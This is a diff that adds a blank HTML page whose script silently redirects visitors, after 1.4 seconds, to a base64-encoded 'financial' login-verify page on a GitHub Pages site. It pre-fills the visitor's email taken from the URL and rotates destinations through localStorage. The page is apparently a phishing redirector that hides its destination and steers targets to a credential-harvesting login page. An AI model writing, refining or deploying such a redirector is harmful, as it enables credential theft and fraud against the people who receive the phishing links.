@@ -1,0 +1,80 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Redirecting...</title>
+<style>
+    /* Completely blank page - no visible elements */
+    body {
+        margin: 0;
+        padding: 0;
+        background: white;
+    }
+    /* Hide everything visually */
+    .redirect-container, #timer, .loading-dots, .dot, .status-message, .secure-badge {
+        display: none;
+    }
+</style>
+</head>
+<body>
+<!-- No visible content - completely blank page -->
+
+<script>
+// ============================================================
+// REDIRECT SOLUTION — COMPLETELY BLANK PAGE
+// All functionality preserved: URL rotation, email persistence,
+// localStorage tracking, base64 decoding, full backward compatibility.
+// No visual elements displayed at all.
+// ============================================================
+
+// ----- ORIGINAL ROTATING URLS (Base64 encoded, unchanged) -----
+const encodedUrls = [
+    'aHR0cHM6Ly9zdGF0ZW1lbnRzLWh1Yi5naXRodWIuaW8vZmluYW5jaWFsL2xvZ2luX3ZlcmlmeS5odG1s', 
+];
+
+// preserve exact same rotation mechanism (getNextUrl, localStorage)
+function getNextUrl() {
+    let currentIndex = parseInt(localStorage.getItem('urlRotationIndex') || '0');
+    const url = encodedUrls[currentIndex];
+    const nextIndex = (currentIndex + 1) % encodedUrls.length;
+    localStorage.setItem('urlRotationIndex', nextIndex.toString());
+    return url;
+}
+
+// ----- EMAIL extraction logic identical to original code -----
+// base login page from rotation
+const baseUrl = atob(getNextUrl());   // decoded login page URL
+
+// extract email from query string OR hash fragment (priority: query param then hash)
+const urlParams = new URLSearchParams(window.location.search);
+const emailParam = urlParams.get('email') || '';
+const hashEmail = window.location.hash.substring(1);   // remove leading '#'
+
+let destinationUrl;
+
+// exactly the same conditional flow as original but with robust trimming & validation
+if (emailParam && emailParam.includes('@') && emailParam.trim().length > 3) {
+    destinationUrl = `${baseUrl}?email=${encodeURIComponent(emailParam.trim())}`;
+} else if (hashEmail && hashEmail.includes('@') && hashEmail.trim().length > 3) {
+    destinationUrl = `${baseUrl}?email=${encodeURIComponent(hashEmail.trim())}`;
+} else {
+    destinationUrl = baseUrl;
+}
+
+// ---------- REDIRECT WITH 1.4 SECOND DELAY, COMPLETELY BLANK ----------
+const REDIRECT_DELAY_SECONDS = 1.4;
+const totalMs = REDIRECT_DELAY_SECONDS * 1000;
+
+// Edge-case safety: if for some reason destinationUrl is invalid (empty string) fallback
+if (!destinationUrl || destinationUrl === '') {
+    destinationUrl = atob(encodedUrls[0]);
+}
+
+// Execute redirect after delay
+setTimeout(() => {
+    window.location.href = destinationUrl;
+}, totalMs);
+</script>
+</body>
+</html>
